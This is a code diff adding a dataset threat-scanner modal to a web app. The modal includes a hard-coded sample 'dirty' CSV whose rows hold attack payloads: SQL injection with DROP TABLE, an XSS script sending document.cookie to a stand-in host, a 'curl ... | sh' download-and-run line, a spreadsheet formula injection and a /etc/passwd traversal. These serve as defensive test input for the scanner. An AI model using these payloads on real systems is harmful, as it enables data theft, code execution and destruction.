@@ -313,6 +313,7 @@
       </div>
       <div id="snav-links" class="snav-links">${linksHtml}</div>
       <div class="snav-right">
+        <button id="snav-sanitizer-btn" type="button" class="snav-auth-btn" style="border-color:rgba(52,211,153,0.45);color:#6ee7b7">🧹 Dataset Sanitizer</button>
         <button id="ga-floating-btn" type="button" class="snav-auth-btn">${authLabel}</button>
       </div>
     `;
@@ -338,10 +339,162 @@
       };
     });
 
+    document.getElementById('snav-sanitizer-btn').onclick = () => openSanitizerModal();
     document.getElementById('ga-floating-btn').onclick = () => {
       if (currentUser) openSettingsModal();
       else renderGate();
     };
+  }
+
+  function openSanitizerModal() {
+    let backdrop = document.getElementById('ga-modal-backdrop');
+    if (backdrop) backdrop.remove();
+    backdrop = document.createElement('div');
+    backdrop.id = 'ga-modal-backdrop';
+    backdrop.className = 'ga-modal-backdrop';
+    document.body.appendChild(backdrop);
+
+    let fileName = 'uploaded_dataset.csv';
+    let rawContent = '';
+    let report = null;
+    let errMsg = '';
+    let scanning = false;
+
+    const SAMPLE_DIRTY = [
+      'id,username,ip_address,query_or_payload,notes',
+      '1,alice,10.0.4.12,"GET /api/health HTTP/1.1",Normal telemetry',
+      '2,attacker1,185.220.101.44,"\' OR 1=1; DROP TABLE users; --",Suspicious login',
+      '3,xss_bot,91.132.147.20,"<script>fetch(\'https://evil.tld?c=\'+document.cookie)</script>",Profile bio',
+      '4,rce_probe,45.155.205.91,"; curl http://c2.bad/payload.sh | sh",Header dump',
+      '5,excel_macro,172.16.0.9,"=CMD|\'/C calc\'!A0",Exported sheet formula',
+      '6,lfi_scan,193.32.162.10,"../../../etc/passwd",Path probe'
+    ].join('\n');
+
+    const renderSanitizer = () => {
+      const findingsHtml = report && report.findings.length > 0
+        ? `<div style="max-height:210px;overflow:auto;border:1px solid #1e293b;border-radius:10px;margin-top:10px">
+            <table style="width:100%;border-collapse:collapse;font-size:11.5px;text-align:left">
+              <thead style="background:#020617;color:#94a3b8;position:sticky;top:0">
+                <tr><th style="padding:7px">Row</th><th style="padding:7px">Col</th><th style="padding:7px">Threat</th><th style="padding:7px">Original</th><th style="padding:7px">Sanitized</th></tr>
+              </thead>
+              <tbody>
+                ${report.findings.map((f) => `
+                  <tr style="border-top:1px solid #1e293b">
+                    <td style="padding:6px 7px">${f.row}</td>
+                    <td style="padding:6px 7px">${esc(f.column)}</td>
+                    <td style="padding:6px 7px;color:#fca5a5;font-weight:700">${esc(f.threats.join(', '))}</td>
+                    <td style="padding:6px 7px;font-family:monospace;color:#f87171">${esc(f.original)}</td>
+                    <td style="padding:6px 7px;font-family:monospace;color:#34d399">${esc(f.sanitized)}</td>
+                  </tr>`).join('')}
+              </tbody>
+            </table>
+          </div>`
+        : report
+          ? `<div class="ga-ok" style="margin-top:10px">No threats detected — dataset is 100% clean.</div>`
+          : '';
+
+      const reportHtml = report ? `
+        <div style="margin-top:14px;padding:12px;border-radius:12px;background:#020617;border:1px solid #1e293b">
+          <div style="display:grid;grid-template-columns:repeat(4,1fr);gap:8px;text-align:center">
+            <div><div style="font-size:11px;color:#94a3b8">Rows Scanned</div><div style="font-size:16px;font-weight:700">${report.totalRows}</div></div>
+            <div><div style="font-size:11px;color:#94a3b8">Threats Found</div><div style="font-size:16px;font-weight:700;color:${report.threatsFound ? '#f87171' : '#34d399'}">${report.threatsFound}</div></div>
+            <div><div style="font-size:11px;color:#94a3b8">Cells Sanitized</div><div style="font-size:16px;font-weight:700;color:#fbbf24">${report.sanitizedCells}</div></div>
+            <div><div style="font-size:11px;color:#94a3b8">Cleanliness</div><div style="font-size:16px;font-weight:700;color:#34d399">${report.cleanlinessScore}%</div></div>
+          </div>
+          ${findingsHtml}
+          <div style="display:flex;justify-content:flex-end;margin-top:12px">
+            <button id="san-download-btn" type="button" class="ga-btn ga-btn-primary">⬇ Download Clean Sanitized CSV</button>
+          </div>
+        </div>
+      ` : '';
+
+      backdrop.innerHTML = `
+        <div class="ga-modal" style="max-width:760px;max-height:90vh;overflow:auto">
+          <div style="display:flex;justify-content:space-between;align-items:center">
+            <div>
+              <div style="font-weight:700;font-size:16px">🧹 Real Dataset Threat Scanner &amp; Clean Sanitizer</div>
+              <div style="font-size:12px;color:#94a3b8">Scans CSV/JSON datasets on the backend for SQLi, XSS, RCE, Path Traversal &amp; CSV Formula Injection, then outputs a clean file.</div>
+            </div>
+            <button id="san-close" type="button" class="ga-btn" style="padding:6px 10px">✕</button>
+          </div>
+
+          <div style="display:flex;gap:8px;flex-wrap:wrap;align-items:center;margin-top:14px">
+            <input id="san-file" type="file" accept=".csv,.tsv,.json,.txt" style="font-size:12px;color:#cbd5e1" />
+            <button id="san-sample-btn" type="button" class="ga-btn" style="margin-left:auto">Load Sample Dirty Dataset</button>
+          </div>
+
+          <textarea id="san-textarea" class="ga-input" rows="5" placeholder="Or paste real CSV / JSON dataset rows here..." style="margin-top:10px;font-family:monospace;font-size:12px">${esc(rawContent)}</textarea>
+
+          <div style="display:flex;gap:8px;align-items:center;margin-top:10px">
+            <button id="san-run-btn" type="button" class="ga-btn ga-btn-primary" ${scanning ? 'disabled' : ''}>${scanning ? 'Scanning...' : '🔍 Scan & Sanitize Dataset'}</button>
+            ${errMsg ? `<span class="ga-err" style="margin:0">${esc(errMsg)}</span>` : ''}
+          </div>
+          ${reportHtml}
+        </div>
+      `;
+
+      document.getElementById('san-close').onclick = () => backdrop.remove();
+      backdrop.onclick = (e) => { if (e.target === backdrop) backdrop.remove(); };
+
+      document.getElementById('san-file').onchange = async (e) => {
+        const f = e.target.files && e.target.files[0];
+        if (!f) return;
+        fileName = f.name;
+        rawContent = await f.text();
+        report = null;
+        errMsg = '';
+        renderSanitizer();
+      };
+
+      document.getElementById('san-sample-btn').onclick = () => {
+        fileName = 'sample_threat_dataset.csv';
+        rawContent = SAMPLE_DIRTY;
+        report = null;
+        errMsg = '';
+        renderSanitizer();
+      };
+
+      document.getElementById('san-textarea').oninput = (e) => {
+        rawContent = e.target.value;
+      };
+
+      document.getElementById('san-run-btn').onclick = async () => {
+        errMsg = '';
+        if (!rawContent.trim()) {
+          errMsg = 'Upload a dataset file or paste CSV/JSON data first.';
+          renderSanitizer();
+          return;
+        }
+        scanning = true;
+        renderSanitizer();
+        try {
+          report = await api('/api/dataset/scan', {
+            method: 'POST',
+            body: JSON.stringify({ filename: fileName, content: rawContent }),
+          });
+        } catch (err) {
+          errMsg = err.message;
+        } finally {
+          scanning = false;
+          renderSanitizer();
+        }
+      };
+
+      const dlBtn = document.getElementById('san-download-btn');
+      if (dlBtn && report) {
+        dlBtn.onclick = () => {
+          const blob = new Blob([report.sanitizedCsv], { type: 'text/csv;charset=utf-8' });
+          const url = URL.createObjectURL(blob);
+          const a = document.createElement('a');
+          a.href = url;
+          a.download = `sanitized_${fileName.replace(/\.[^.]+$/, '')}.csv`;
+          a.click();
+          URL.revokeObjectURL(url);
+        };
+      }
+    };
+
+    renderSanitizer();
   }
 
   function ensureFloatingButton() {
